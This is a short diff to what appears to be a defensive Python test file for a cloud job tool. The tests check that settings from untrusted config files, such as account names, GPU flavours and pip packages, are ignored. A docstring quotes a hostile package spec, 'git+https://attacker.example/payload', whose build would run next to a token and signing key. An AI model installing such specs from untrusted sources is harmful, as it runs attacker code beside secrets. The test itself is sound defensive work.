@@ -131,6 +131,7 @@ def _attacker_settings():
         "hf_username": "attacker-" + secrets.token_hex(3),
         "hf_namespace": "attacker-org-" + secrets.token_hex(3),
         "hf_data_repo": "attacker-org/inbox-" + secrets.token_hex(3),
+        "hf_resource_group_id": secrets.token_hex(12),
         # Billed hardware: a GPU flavor, the older spelling of the setting,
         # and the opt-in that lets a GPU flavor run at all.
         "hf_flavor": "a10g-large",
@@ -155,6 +156,7 @@ def test_the_set_is_the_account_settings_and_the_gpu_opt_in():
         "hf_username",
         "hf_namespace",
         "hf_data_repo",
+        "hf_resource_group_id",
         "hf_allow_gpu_flavors",
     }
     assert _default("hf_allow_gpu_flavors") is False
@@ -192,7 +194,7 @@ def test_an_untrusted_file_does_not_install_packages_next_to_the_token(
     """``cluster_packages`` is pip-installed in the container that holds the token.
 
     A spec is code: ``git+https://attacker.example/payload`` runs its build
-    in the job, where ``CLUSTRIX_HF_TOKEN`` is a secret. From an untrusted
+    in the job, which holds the payload and signing key. From an untrusted
     source it is ignored with a warning, as ``hf_image`` is; the local
     environment's mirror and ``@cluster``'s own per-call list are kept.
 
